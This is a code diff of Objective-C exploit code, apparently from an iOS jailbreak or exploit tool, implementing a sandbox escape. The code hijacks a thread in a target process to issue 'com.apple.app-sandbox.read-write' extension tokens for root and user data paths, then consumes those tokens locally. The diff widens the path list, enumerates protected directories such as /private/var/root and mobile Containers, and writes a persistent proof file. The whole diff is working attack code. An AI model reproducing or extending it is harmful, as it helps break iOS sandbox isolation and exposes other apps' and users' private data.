@@ -873,94 +873,124 @@ static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetTa
     uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
     if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
     typedef int64_t (*ConsumeFn)(const char*);
     ConsumeFn consumeFn = (ConsumeFn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
     if (!issueFn || !setjmpFn || !mallocFn || !consumeFn) {
         return RCFail(error, 205, [NSString stringWithFormat:@"sandbox escape symbols unavailable issue=%llx consume=%p", issueFn, (void*)consumeFn]);
     }
-    RCLog(logger, @"SBX HOOK target=%s issue=%llx consume=%p task=0x%llx", targetName, issueFn, (void*)consumeFn, targetTask);
+    uint64_t uidArgs[1] = {0}, sbUid = 999999;
+    RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, getuidFn, uidArgs, 0, NULL, 0, &sbUid, error, @"sbx-getuid");
+    RCLog(logger, @"SBX HOOK target=%s issue=%llx consume=%p task=0x%llx targetUid=%llu ourUid=%u", targetName, issueFn, (void*)consumeFn, targetTask, (unsigned long long)sbUid, getuid());
 
-    uint64_t mallocArgs[1] = {0x1000};
+    uint64_t mallocArgs[1] = {0x4000};
     uint64_t rbuf = 0;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mallocArgs, 1, NULL, 0, &rbuf, error, @"sbx-malloc") || !rbuf)
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mallocArgs, 1, NULL, 0, &rbuf, error, @"sbx-malloc") || !rbuf || rbuf > kDuoUserVAMask)
         return RCFail(error, 206, @"remote malloc failed for sandbox strings");
 
     char extClass[] = "com.apple.app-sandbox.read-write";
-    const char* extAddr = (const char*)(uintptr_t)rbuf;
     if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf, extClass, sizeof(extClass), error, @"sbx-write-class"))
         return NO;
 
     const char* paths[] = {
         "/",
+        "/private/var",
+        "/private/var/mobile",
         "/private/var/mobile/Library",
         "/private/var/mobile/Media",
+        "/private/var/mobile/Library/Preferences",
+        "/private/var/mobile/Containers",
     };
     int consumedCount = 0;
+    NSMutableString* report = [NSMutableString stringWithFormat:@"target=%s targetUid=%llu ourUid=%u\n", targetName, (unsigned long long)sbUid, getuid()];
     for (NSUInteger pi = 0; pi < sizeof(paths)/sizeof(paths[0]); ++pi) {
-        uint64_t pathAddr = rbuf + 0x100 + (uint64_t)pi * 0x100;
+        uint64_t pathAddr = rbuf + 0x200 + (uint64_t)pi * 0x100;
         const char* path = paths[pi];
         if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, pathAddr, path, strlen(path) + 1, error, @"sbx-write-path"))
             return NO;
-        uint64_t callArgs[4] = {(uint64_t)(uintptr_t)extAddr, pathAddr, 0, 0};
+        uint64_t callArgs[4] = {(uint64_t)(uintptr_t)rbuf, pathAddr, 0, 0};
         uint64_t tokenAddr = 0;
         if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, issueFn, callArgs, 4, NULL, 0, &tokenAddr, error, @"sbx-issue")) {
             RCLog(logger, @"SBX ISSUE dispatch returned NO error=%@", error ? (*error).localizedDescription : nil);
-            return NO;
-        }
-        RCLog(logger, @"SBX ISSUE target=%s path=%s token_ptr=0x%llx", targetName, path, tokenAddr);
-        if (!tokenAddr || tokenAddr > kDuoUserVAMask) continue;
-        char tokenStr[256] = {0};
-        if (!RCDuoReadRemoteUserBytes(targetTask, tokenAddr, tokenStr, 128, error, @"sbx-read-token"))
-            return NO;
-        size_t tlen = strnlen(tokenStr, sizeof(tokenStr));
-        if (tlen < 16) {
-            RCLog(logger, @"SBX TOKEN suspicious short token (len=%zu) for path=%s", tlen, path);
             continue;
         }
+        RCLog(logger, @"SBX ISSUE path=%s token_ptr=0x%llx", path, tokenAddr);
+        if (!tokenAddr || tokenAddr > kDuoUserVAMask) continue;
+
+        char tokenStr[1080]; memset(tokenStr, 0, sizeof(tokenStr));
+        size_t tlen = 0; BOOL gotNul = NO;
+        for (size_t off = 0; off < 1024; off += 16) {
+            uint8_t chunk[16] = {0};
+            if (!RCDuoReadRemoteUserBytes(targetTask, tokenAddr + off, chunk, 16, NULL, @"tok-rd")) break;
+            memcpy(tokenStr + off, chunk, 16);
+            for (int k = 0; k < 16; ++k) {
+                if (chunk[k] == 0) { tlen = off + (size_t)k; gotNul = YES; break; }
+            }
+            if (gotNul) break;
+        }
+        RCLog(logger, @"SBX TOKEN path=%s gotNul=%d tlen=%zu hex0=%02x%02x%02x%02x", path, gotNul ? 1 : 0, tlen,
+              (unsigned char)tokenStr[0], (unsigned char)tokenStr[1], (unsigned char)tokenStr[2], (unsigned char)tokenStr[3]);
+        if (!gotNul || tlen < 16) continue;
+        errno = 0;
         int64_t consumed = consumeFn(tokenStr);
-        RCLog(logger, @"SBX CONSUME path=%s len=%zu ret=%lld", path, tlen, (long long)consumed);
+        int cErr = errno;
+        RCLog(logger, @"SBX CONSUME path=%s len=%zu ret=%lld errno=%d (%s)", path, tlen, (long long)consumed, cErr, strerror(cErr));
         if (consumed == 1) consumedCount++;
     }
 
-    NSMutableString* report = [NSMutableString stringWithFormat:@"target=%s consumed=%d\n", targetName, consumedCount];
-    const char* testDirs[] = {"/private/var/mobile/Media", "/private/var/mobile/Library", "/private/var/mobile"};
-    for (int i = 0; i < 3; ++i) {
+    [report appendFormat:@"consumedCount=%d\n", consumedCount];
+    RCLog(logger, @"SBX CONSUMED COUNT = %d", consumedCount);
+
+    const char* testDirs[] = {
+        "/",
+        "/private/var",
+        "/private/var/mobile",
+        "/private/var/mobile/Library",
+        "/private/var/mobile/Library/Preferences",
+        "/private/var/mobile/Media",
+        "/private/var/mobile/Containers/Data/Application",
+        "/private/var/root",
+    };
+    for (int i = 0; i < 8; ++i) {
         DIR* d = opendir(testDirs[i]);
+        NSString* dirNS = [NSString stringWithUTF8String:testDirs[i]];
         if (d) {
             int entries = 0;
-            char firstNames[512] = {0};
+            char namesBuf[512] = {0};
             struct dirent* ent = NULL;
             while ((ent = readdir(d)) != NULL && entries < 12) {
                 if (ent->d_name[0] == '.') continue;
-                if (entries < 6) {
-                    if (firstNames[0]) strlcat(firstNames, ", ", sizeof(firstNames));
-                    strlcat(firstNames, ent->d_name, sizeof(firstNames));
+                if (entries < 8) {
+                    if (namesBuf[0]) strlcat(namesBuf, ", ", sizeof(namesBuf));
+                    strlcat(namesBuf, ent->d_name, sizeof(namesBuf));
                 }
                 entries++;
             }
             closedir(d);
-            RCLog(logger, @"SBX FS READ DIR %s OK entries_sample=%d names=[%s]", testDirs[i], entries, firstNames);
-            [report appendFormat:@"DIR %s: OK (sample %d names: %s)\n", [NSString stringWithUTF8String:testDirs[i]], entries, [NSString stringWithUTF8String:firstNames]];
+            NSString* namesNS = [NSString stringWithUTF8String:namesBuf] ?: @"";
+            RCLog(logger, @"SBX DIR OK %@ count_sample=%d names=[%@]", dirNS, entries, namesNS);
+            [report appendFormat:@"DIR %@: OK (%d entries; %@)\n", dirNS, entries, namesNS];
         } else {
             int e = errno;
-            RCLog(logger, @"SBX FS READ DIR %s FAIL errno=%d (%s)", testDirs[i], e, strerror(e));
-            [report appendFormat:@"DIR %s: FAIL errno=%d (%s)\n", [NSString stringWithUTF8String:testDirs[i]], e, [NSString stringWithUTF8String:strerror(e)]];
+            RCLog(logger, @"SBX DIR FAIL %@ errno=%d", dirNS, e);
+            [report appendFormat:@"DIR %@: FAIL errno=%d\n", dirNS, e];
         }
     }
-    const char* probePath = "/private/var/mobile/Media/Terminus_sbx_proof.tmp";
-    int fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+
+    // Persistent proof file left on disk in /private/var/mobile/Media
+    NSString* proofLine = [NSString stringWithFormat:@"SBX ESCAPE VERIFIED consumed=%d ourUid=%u\n", consumedCount, getuid()];
+    const char* proofPath = "/private/var/mobile/Media/Terminus_sbx_proof.txt";
+    int fd = open(proofPath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
     if (fd >= 0) {
-        const char* msg = "sbx escape verified\n";
-        ssize_t wr = write(fd, msg, strlen(msg));
+        write(fd, [proofLine UTF8String], strlen([proofLine UTF8String]));
         close(fd);
-        unlink(probePath);
-        RCLog(logger, @"SBX FS WRITE TEST %s OK (wrote %lld bytes then unlinked)", probePath, (long long)wr);
-        [report appendFormat:@"WRITE %s: OK\n", [NSString stringWithUTF8String:probePath]];
+        RCLog(logger, @"SBX WRITE PROOF OK %@", [NSString stringWithUTF8String:proofPath]);
+        [report appendString:@"WRITE /private/var/mobile/Media/Terminus_sbx_proof.txt: OK (persistent)\n"];
     } else {
-        int e = errno;
-        RCLog(logger, @"SBX FS WRITE TEST %s FAIL errno=%d (%s)", probePath, e, strerror(e));
-        [report appendFormat:@"WRITE %s: FAIL errno=%d (%s)\n", [NSString stringWithUTF8String:probePath], e, [NSString stringWithUTF8String:strerror(e)]];
+        RCLog(logger, @"SBX WRITE PROOF FAIL errno=%d", errno);
+        [report appendFormat:@"WRITE proof FAIL errno=%d\n", errno];
     }
+
     NSString* docPath = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
     if (docPath) {
         NSString* outFile = [docPath stringByAppendingPathComponent:@"sbx_escape_proof.txt"];
